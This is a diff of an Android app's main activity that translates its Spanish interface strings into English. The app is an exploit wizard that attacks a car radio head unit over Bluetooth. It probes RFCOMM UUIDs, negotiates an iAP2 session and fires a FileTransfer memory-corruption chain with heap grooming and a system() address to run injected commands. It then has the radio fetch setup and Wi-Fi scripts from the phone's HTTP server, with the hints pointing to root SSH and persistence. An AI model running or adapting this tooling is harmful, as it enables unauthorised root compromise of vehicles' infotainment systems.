@@ -134,10 +134,10 @@ class MainActivity : Activity() {
                 if (i == wizard.index) View.VISIBLE else View.GONE
             val st = findViewById<TextView>(resId("st_${s.id}"))
             st.text = when (wizard.status(s.id)) {
-                StepStatus.DONE -> "✅ Hecho"
+                StepStatus.DONE -> "✅ Done"
                 StepStatus.ACTIVE ->
-                    if (wizard.satisfied(s)) "🔵 En curso — listo para «Siguiente ▶»" else "🔵 En curso"
-                StepStatus.PENDING -> "⬜ Pendiente"
+                    if (wizard.satisfied(s)) "🔵 In progress — ready for Next ▶" else "🔵 In progress"
+                StepStatus.PENDING -> "⬜ Pending"
             }
             findViewById<TextView>(resId("th_${s.id}")).text =
                 hintOverride[s.id] ?: Steps.HINT[s.id] ?: ""
@@ -146,9 +146,9 @@ class MainActivity : Activity() {
         val sat = wizard.satisfiedCurrent()
         btnNext.isEnabled = sat && !wizard.isLast
         btnNext.text = when {
-            wizard.isLast -> "Fin — copia la evidencia del log"
-            sat -> "Siguiente ▶"
-            else -> "Completa los checks de este paso"
+            wizard.isLast -> "End — copy the evidence from the log"
+            sat -> "Next ▶"
+            else -> "Complete the checks for this step"
         }
     }
 
@@ -167,16 +167,16 @@ class MainActivity : Activity() {
         }
         val names = bonded.map { "${it.name ?: "?"} (${it.address})" }
         spinnerDevices.adapter = ArrayAdapter(this, android.R.layout.simple_spinner_item, names)
-        log("pareados: ${names.size}")
+        log("bonded: ${names.size}")
         if (names.isEmpty()) {
-            hint("pair", "No hay dispositivos pareados — empareja la radio primero (arriba).")
+            hint("pair", "No bonded devices — pair the radio first (above).")
         }
     }
 
     private fun selectedDevice(): android.bluetooth.BluetoothDevice? {
         val i = spinnerDevices.selectedItemPosition
         if (i < 0 || i >= bonded.size) {
-            log("selecciona un dispositivo pareado primero")
+            log("select a bonded device first")
             return null
         }
         return bonded[i]
@@ -192,7 +192,7 @@ class MainActivity : Activity() {
                 try {
                     out.add(UUID.fromString(t))
                 } catch (x: Throwable) {
-                    log("UUID custom inválido: $t")
+                    log("invalid custom UUID: $t")
                 }
             }
         }
@@ -256,11 +256,11 @@ class MainActivity : Activity() {
             logRxHex(b)
             if (sessionActive) session.feed(b)
         }
-        link.onDisconnected = { ui { tvConnStatus.text = "desconectado" } }
+        link.onDisconnected = { ui { tvConnStatus.text = "disconnected" } }
         link.onConnected = {
             ui {
-                tvConnStatus.text = "conectado"
-                hint("canal", "Canal abierto. Continúa al paso de DETECT/sesión.")
+                tvConnStatus.text = "connected"
+                hint("canal", "Channel open. Continue to the DETECT/session step.")
                 autoCheck("canal", "conectado")
             }
         }
@@ -270,8 +270,8 @@ class MainActivity : Activity() {
                 tvServerLog.text = tvServerLog.text.toString() + entry + "\n"
                 if (!oracleHit) {
                     oracleHit = true
-                    hint("post", "✅ ORÁCULO: la radio hizo una petición HTTP — canal de vuelta " +
-                        "end-to-end confirmado. Anótalo en la evidencia (paso 7).")
+                    hint("post", "✅ ORACLE: the radio made an HTTP request — end-to-end return channel " +
+                        "confirmed. Add it to the evidence (step 7).")
                     wizard.setStatus("post", StepStatus.DONE)
                     render()
                 }
@@ -281,10 +281,10 @@ class MainActivity : Activity() {
         session.onStateChanged = { s ->
             ui {
                 val ft = if (session.ftSessionId < 0) "auto" else Iap2Link.hex2(session.ftSessionId)
-                tvSessionStatus.text = "sesión: $s  ftSession=0x$ft"
+                tvSessionStatus.text = "session: $s  ftSession=0x$ft"
                 if (s == Iap2Session.State.NORMAL) {
-                    hint("sesion", "NORMAL alcanzado — enlace listo para FileTransfer. " +
-                        "Continúa al exploit.")
+                    hint("sesion", "NORMAL reached — link ready for FileTransfer. " +
+                        "Continue to the exploit.")
                     autoCheck("sesion", "normal")
                 }
                 render()
@@ -304,12 +304,12 @@ class MainActivity : Activity() {
         btnLogToggle.setOnClickListener {
             val show = llLog.visibility != View.VISIBLE
             llLog.visibility = if (show) View.VISIBLE else View.GONE
-            btnLogToggle.text = if (show) "Ocultar log ▲" else "Ver log ▼"
+            btnLogToggle.text = if (show) "Hide log ▲" else "View log ▼"
         }
         findViewById<Button>(R.id.btn_copy_log).setOnClickListener {
             val cm = getSystemService(CLIPBOARD_SERVICE) as ClipboardManager
             cm.setPrimaryClip(ClipData.newPlainText("bt-door-log", tvLog.text))
-            log("log copiado al portapapeles (${tvLog.text.length} chars)")
+            log("log copied to clipboard (${tvLog.text.length} chars)")
         }
         findViewById<Button>(R.id.btn_clear_log).setOnClickListener { tvLog.text = "" }
         bindAdv("btn_adv_canal", "ll_adv_canal")
@@ -329,7 +329,7 @@ class MainActivity : Activity() {
             try {
                 startActivity(Intent(Settings.ACTION_BLUETOOTH_SETTINGS))
             } catch (t: Throwable) {
-                log("ajustes BT: ${t.message}")
+                log("BT settings: ${t.message}")
             }
         }
 
@@ -338,9 +338,9 @@ class MainActivity : Activity() {
             Thread {
                 val ok = link.listen(BtHelpers.UUID_IAP2_ACC, "iAP2-acc")
                 ui {
-                    tvConnStatus.text = if (ok) "escuchando …cacaff" else "listen falló (ver log)"
-                    if (!ok) hint("canal", "El listen falló — mira el log; puede que la radio " +
-                        "no registre ese UUID. Prueba …cafe o la sonda.")
+                    tvConnStatus.text = if (ok) "listening …cacaff" else "listen failed (see log)"
+                    if (!ok) hint("canal", "Listen failed — see the log; the radio may not " +
+                        "register that UUID. Try …cafe or the probe.")
                 }
             }.start()
         }
@@ -348,15 +348,15 @@ class MainActivity : Activity() {
             Thread {
                 val ok = link.listen(BtHelpers.UUID_IAP2_DEV, "iAP2-dev")
                 ui {
-                    tvConnStatus.text = if (ok) "escuchando …cafe" else "listen falló (ver log)"
-                    if (!ok) hint("canal", "El listen falló — mira el log; prueba …cacaff o la sonda.")
+                    tvConnStatus.text = if (ok) "listening …cafe" else "listen failed (see log)"
+                    if (!ok) hint("canal", "Listen failed — see the log; try …cacaff or the probe.")
                 }
             }.start()
         }
         findViewById<Button>(R.id.btn_probe_uuids).setOnClickListener {
             val dev = selectedDevice() ?: return@setOnClickListener
             val uuids = probeUuids()
-            hint("canal", "Sonda en curso… mira el log (OK/fail por UUID).")
+            hint("canal", "Probe running… watch the log (OK/fail per UUID).")
             Thread {
                 val res = link.probe(dev, uuids)
                 ui {
@@ -364,15 +364,15 @@ class MainActivity : Activity() {
                     if (winner != null) {
                         winnerUuid = winner
                         btnConnectWinner.visibility = View.VISIBLE
-                        btnConnectWinner.text = "Conectar con UUID ganador (…${winner.toString().takeLast(12)})"
-                        hint("canal", "UUID ganador: $winner — pulsa «Conectar con UUID ganador» " +
-                            "y anótalo para la evidencia.")
+                        btnConnectWinner.text = "Connect with winning UUID (…${winner.toString().takeLast(12)})"
+                        hint("canal", "Winning UUID: $winner — tap Connect with winning UUID " +
+                            "and note it for the evidence.")
                     } else {
                         winnerUuid = null
                         btnConnectWinner.visibility = View.GONE
-                        hint("canal", "Ningún UUID respondió (gap #1 esperado en Denso). Prueba el " +
-                            "modo escucha —la radio debe iniciar— o, si ya registraste la evidencia " +
-                            "en el log, marca «sin resultado» y continúa.")
+                        hint("canal", "No UUID responded (gap #1 expected on Denso). Try listen " +
+                            "mode —the radio must initiate— or, if you already logged the " +
+                            "evidence, check no-result and continue.")
                     }
                 }
             }.start()
@@ -381,50 +381,50 @@ class MainActivity : Activity() {
             val dev = selectedDevice() ?: return@setOnClickListener
             val w = winnerUuid
             if (w == null) {
-                log("sin UUID ganador — ejecuta la sonda primero")
+                log("no winning UUID — run the probe first")
                 return@setOnClickListener
             }
             Thread {
                 val ok = link.connectUuid(dev, w)
-                ui { tvConnStatus.text = if (ok) "conectado ($w)" else "falló conectar $w" }
+                ui { tvConnStatus.text = if (ok) "connected ($w)" else "connect $w failed" }
             }.start()
         }
         findViewById<Button>(R.id.btn_connect_channel).setOnClickListener {
             val dev = selectedDevice() ?: return@setOnClickListener
             val ch = etChannel.text.toString().toIntOrNull()
             if (ch == null) {
-                log("canal inválido")
+                log("invalid channel")
                 return@setOnClickListener
             }
             Thread {
                 val ok = link.connectChannelHidden(dev, ch)
-                ui { tvConnStatus.text = if (ok) "conectado canal $ch" else "falló canal $ch" }
+                ui { tvConnStatus.text = if (ok) "connected channel $ch" else "channel $ch failed" }
             }.start()
         }
         findViewById<Button>(R.id.btn_disconnect).setOnClickListener {
             link.close()
             sessionActive = false
-            ui { tvConnStatus.text = "desconectado" }
-            log("socket cerrado")
+            ui { tvConnStatus.text = "disconnected" }
+            log("socket closed")
         }
 
         // ── paso 4: DETECT + sesión ──
         findViewById<Button>(R.id.btn_send_detect).setOnClickListener {
             val ok = link.send(Iap2Link.DETECT_MARKER)
             log("TX DETECT FF 55 02 00 EE 10 (ok=$ok)")
-            hint("sesion", if (ok) "DETECT enviado — ¿hay RX de la radio en el log? " +
-                "Si no, mira las opciones avanzadas (dataControl 00) o registra la evidencia."
-            else "Sin socket conectado — vuelve al paso del canal.")
+            hint("sesion", if (ok) "DETECT sent — any RX from the radio in the log? " +
+                "If not, check advanced options (dataControl 00) or log the evidence."
+            else "No socket connected — go back to the channel step.")
         }
         findViewById<CheckBox>(R.id.cb_initiate_detect).setOnCheckedChangeListener { _, v ->
             session.initiateDetect = v
-            log(if (v) "modo DETECT: el móvil inicia (reintento 1 s)"
-            else "modo DETECT: se espera el de la radio (eco único)")
+            log(if (v) "DETECT mode: phone initiates (1 s retry)"
+            else "DETECT mode: waiting for the radio (single echo)")
         }
         findViewById<Button>(R.id.btn_start_session).setOnClickListener {
             if (!link.running) {
-                log("AVISO: sin socket RFCOMM conectado — la sesión no tendrá pipe")
-                hint("sesion", "No hay canal conectado — vuelve al paso anterior.")
+                log("WARNING: no RFCOMM socket connected — session will have no pipe")
+                hint("sesion", "No channel connected — go back to the previous step.")
             }
             val dc = etDataCtrl.text.toString().trim().removePrefix("0x").removePrefix("0X")
                 .toIntOrNull(16)
@@ -432,7 +432,7 @@ class MainActivity : Activity() {
                 session.dataControl = dc
                 log("dataControl DATA = 0x${Iap2Link.hex2(dc)}")
             } else {
-                log("dataControl hex inválido ('$dc') — se mantiene 0x${Iap2Link.hex2(session.dataControl)}")
+                log("invalid dataControl hex ('$dc') — keeping 0x${Iap2Link.hex2(session.dataControl)}")
             }
             sessionActive = true
             session.start()
@@ -447,7 +447,7 @@ class MainActivity : Activity() {
                 val ok = link.send(b)
                 log("TX ${b.size}B hex (ok=$ok): ${BtHelpers.bytesToHex(b)}")
             } catch (t: Throwable) {
-                log("hex inválido: ${t.message}")
+                log("invalid hex: ${t.message}")
             }
         }
 
@@ -463,15 +463,15 @@ class MainActivity : Activity() {
         }
         findViewById<Button>(R.id.btn_run_exploit).setOnClickListener {
             AlertDialog.Builder(this)
-                .setTitle("⚠ Exploit — confirmar seguridad")
-                .setMessage("Unidad propia, coche parado o banco, RAM-only (si falla, ~3 min " +
-                    "apagada y se recupera sola).\n\nLa app NUNCA flashea. La persistencia " +
-                    "(paso 6) requiere backup verificado previo de ESA unidad.\n\n¿Ejecutar la cadena FT?")
-                .setPositiveButton("Ejecutar") { _, _ ->
+                .setTitle("⚠ Exploit — safety confirmation")
+                .setMessage("Own unit, car parked or bench, RAM-only (if it fails, off ~3 min " +
+                    "and recovers by itself).\n\nThe app NEVER flashes. Persistence " +
+                    "(step 6) requires a prior verified backup of THAT unit.\n\nRun the FT chain?")
+                .setPositiveButton("Run") { _, _ ->
                     autoCheck("exploit", "seguro")
                     runExploit()
                 }
-                .setNegativeButton("Cancelar", null)
+                .setNegativeButton("Cancel", null)
                 .show()
         }
 
@@ -480,9 +480,9 @@ class MainActivity : Activity() {
         findViewById<Button>(R.id.btn_gen_setup).setOnClickListener { genSetup() }
         btnServer.setOnClickListener { toggleServer() }
 
-        tvPhoneIps.text = "IPs del teléfono: " + BtHelpers.ipv4List().joinToString(", ")
+        tvPhoneIps.text = "Phone IPs: " + BtHelpers.ipv4List().joinToString(", ")
         refreshDevices()
-        log("BT Door asistente listo — permisos BT OK=${BtHelpers.hasBtPermissions(this)}")
+        log("BT Door wizard ready — BT permissions OK=${BtHelpers.hasBtPermissions(this)}")
         render()
     }
 
@@ -500,57 +500,57 @@ class MainActivity : Activity() {
         b.setOnClickListener {
             val show = ll.visibility != View.VISIBLE
             ll.visibility = if (show) View.VISIBLE else View.GONE
-            b.text = if (show) "⚙ Ocultar avanzadas" else "⚙ Opciones avanzadas"
+            b.text = if (show) "⚙ Hide advanced" else "⚙ Advanced options"
         }
     }
 
     private fun runExploit() {
         val cmd = etCommand.text.toString()
         FtDatagram.validateCommand(cmd)?.let {
-            tvExploitStatus.text = "comando inválido: $it"
-            hint("exploit", "Comando inválido: $it — usa un preset o texto libre ≤55 caracteres ASCII.")
+            tvExploitStatus.text = "invalid command: $it"
+            hint("exploit", "Invalid command: $it — use a preset or free text ≤55 ASCII characters.")
             return
         }
         val sysHex = etSystem.text.toString().trim().removePrefix("0x").removePrefix("0X")
         val sys = try {
             sysHex.toLong(16)
         } catch (t: Throwable) {
-            tvExploitStatus.text = "&system hex inválido"
+            tvExploitStatus.text = "invalid &system hex"
             return
         }
         val groom = etGroom.text.toString().toIntOrNull() ?: 200
         val attempts = etAttempts.text.toString().toIntOrNull() ?: 3
         if (session.state != Iap2Session.State.NORMAL) {
-            tvExploitStatus.text = "sesión no NORMAL (${session.state}) — inicia la sesión iAP2 primero"
-            hint("exploit", "La sesión no está en NORMAL (${session.state}) — vuelve al paso 4 " +
-                "y logra NEGOTIATE→NORMAL antes de disparar.")
+            tvExploitStatus.text = "session not NORMAL (${session.state}) — start the iAP2 session first"
+            hint("exploit", "Session not in NORMAL (${session.state}) — go back to step 4 " +
+                "and reach NEGOTIATE→NORMAL before firing.")
             return
         }
-        tvExploitStatus.text = "ejecutando…"
-        hint("exploit", "Cadena FT en curso — el disparo es a ciegas; al terminar verifica " +
-            "oráculo (paso 6) o DLT.")
+        tvExploitStatus.text = "running…"
+        hint("exploit", "FT chain running — the trigger is blind; when done verify " +
+            "oracle (step 6) or DLT.")
         val cfg = ExploitRunner.Config(
             command = cmd, systemAddr = sys, groomCount = groom, attempts = attempts
         )
         ExploitRunner(session) { log(it) }.run(cfg) { outcome ->
             val msg = when (outcome) {
-                is ExploitRunner.Outcome.LinkNotNormal -> "ABORT: sesión ≠ NORMAL"
-                is ExploitRunner.Outcome.CommandInvalid -> "ABORT: comando inválido: ${outcome.reason}"
+                is ExploitRunner.Outcome.LinkNotNormal -> "ABORT: session ≠ NORMAL"
+                is ExploitRunner.Outcome.CommandInvalid -> "ABORT: invalid command: ${outcome.reason}"
                 is ExploitRunner.Outcome.BadConfig -> "ABORT: ${outcome.reason}"
                 is ExploitRunner.Outcome.Fired ->
-                    "DISPARADO: ${outcome.attemptsUsed} intentos, ${outcome.datagrams} datagramas " +
-                        "(tids ${outcome.tids}) — comprueba oráculos (DLT/hotspot/HTTP)"
+                    "FIRED: ${outcome.attemptsUsed} attempts, ${outcome.datagrams} datagrams " +
+                        "(tids ${outcome.tids}) — check oracles (DLT/hotspot/HTTP)"
             }
             ui {
                 tvExploitStatus.text = msg
                 when (outcome) {
                     is ExploitRunner.Outcome.Fired -> {
                         wizard.setStatus("exploit", StepStatus.DONE)
-                        hint("exploit", "DISPARADO — verifica el oráculo (paso 6) o el DLT. " +
-                            "Si el comando era sshd y la radio sigue viva: SSH root :5657.")
+                        hint("exploit", "FIRED — verify the oracle (step 6) or the DLT. " +
+                            "If the command was sshd and the radio is still alive: SSH root :5657.")
                     }
-                    else -> hint("exploit", "No disparó ($msg) — revisa el log; sube intentos " +
-                        "(avanzadas) si la adyacencia no convergió (gap #7).")
+                    else -> hint("exploit", "Did not fire ($msg) — check the log; raise attempts " +
+                        "(advanced) if adjacency did not converge (gap #7).")
                 }
             }
             log("exploit: $msg")
@@ -564,8 +564,8 @@ class MainActivity : Activity() {
         val ips = BtHelpers.ipv4List()
         val ip = ips.firstOrNull()
         if (ip == null) {
-            log("sin IP del teléfono — activa WiFi/hotspot primero")
-            hint("post", "El teléfono no tiene IP — activa WiFi o hotspot y reintenta.")
+            log("no phone IP — enable WiFi/hotspot first")
+            hint("post", "The phone has no IP — enable WiFi or hotspot and retry.")
             return null
         }
         val port = etPort.text.toString().toIntOrNull() ?: ScriptGen.DEFAULT_PORT
@@ -579,23 +579,23 @@ class MainActivity : Activity() {
         rounds.forEachIndexed { i, r ->
             val err = ScriptGen.checkCmd(r)
             sb.append("R").append(i + 1).append(" [").append(r.length).append(" chars] ")
-                .append(if (err == null) "OK\n" else "EXCEDE: $err\n")
+                .append(if (err == null) "OK\n" else "TOO LONG: $err\n")
                 .append("  ").append(r).append("\n")
         }
-        ScriptGen.validateRounds(rounds)?.let { sb.append("AVISO: ").append(it).append("\n") }
-        sb.append("Nota: cada round = un system() ≤55 chars; el re-trigger multiround " +
-            "en la misma sesión viva es [GAP banco E.4].")
+        ScriptGen.validateRounds(rounds)?.let { sb.append("WARNING: ").append(it).append("\n") }
+        sb.append("Note: each round = one system() ≤55 chars; multi-round re-trigger " +
+            "in the same live session is [bench GAP E.4].")
         tvRounds.text = sb.toString()
         httpServer.wifiScript = { ScriptGen.wifiScript(cfg) }
-        log("rounds wifi-join generados (ip=${cfg.phoneIp} port=${cfg.port} iface=${cfg.iface})")
-        hint("post", "Rounds generados — cópialos y envÍalos desde el paso 5 uno a uno " +
-            "(cada round = un system() ≤55). También quedan servidos en /wifi.sh.")
+        log("wifi-join rounds generated (ip=${cfg.phoneIp} port=${cfg.port} iface=${cfg.iface})")
+        hint("post", "Rounds generated — copy them and send from step 5 one by one " +
+            "(each round = one system() ≤55). Also served at /wifi.sh.")
     }
 
     private fun genSetup() {
         val pk = etPubkey.text.toString().trim()
         ScriptGen.validatePubkey(pk)?.let {
-            tvSetupPreview.text = "pubkey inválida: $it"
+            tvSetupPreview.text = "invalid pubkey: $it"
             return
         }
         val cfg = wifiCfgFromUi() ?: ScriptGen.WifiConfig("", "", "mlan0", "192.168.1.1")
@@ -603,10 +603,10 @@ class MainActivity : Activity() {
             val sh = ScriptGen.setupSh(cfg, pk)
             tvSetupPreview.text = sh
             httpServer.setupScript = { sh }
-            log("setup.sh generado (${sh.length} chars) — el servidor lo sirve en /setup.sh")
-            hint("post", "setup.sh generado y listo en /setup.sh — activa el servidor y espera " +
-                "la petición de la radio (oráculo). Recordatorio: deja persistencia; solo con " +
-                "backup verificado previo.")
+            log("setup.sh generated (${sh.length} chars) — served by the server at /setup.sh")
+            hint("post", "setup.sh generated and ready at /setup.sh — start the server and wait " +
+                "for the radio request (oracle). Reminder: leaves persistence; only with " +
+                "a prior verified backup.")
         } catch (e: IllegalArgumentException) {
             tvSetupPreview.text = "error: ${e.message}"
         }
@@ -616,17 +616,17 @@ class MainActivity : Activity() {
         if (serverRunning) {
             httpServer.stop()
             serverRunning = false
-            btnServer.text = "Servidor ON"
+            btnServer.text = "Server ON"
         } else {
             val port = etPort.text.toString().toIntOrNull() ?: ScriptGen.DEFAULT_PORT
             if (httpServer.start(port)) {
                 serverRunning = true
-                btnServer.text = "Servidor OFF"
-                tvServerLog.text = "oráculo: peticiones HTTP de la HU ↓\n"
-                hint("post", "Servidor ON en :$port — cada GET de la radio prueba el canal " +
-                    "de vuelta end-to-end.")
+                btnServer.text = "Server OFF"
+                tvServerLog.text = "oracle: HTTP requests from the HU ↓\n"
+                hint("post", "Server ON on :$port — each GET from the radio tests the return " +
+                    "channel end-to-end.")
             } else {
-                log("el servidor no pudo escuchar en :$port")
+                log("server could not listen on :$port")
             }
         }
     }
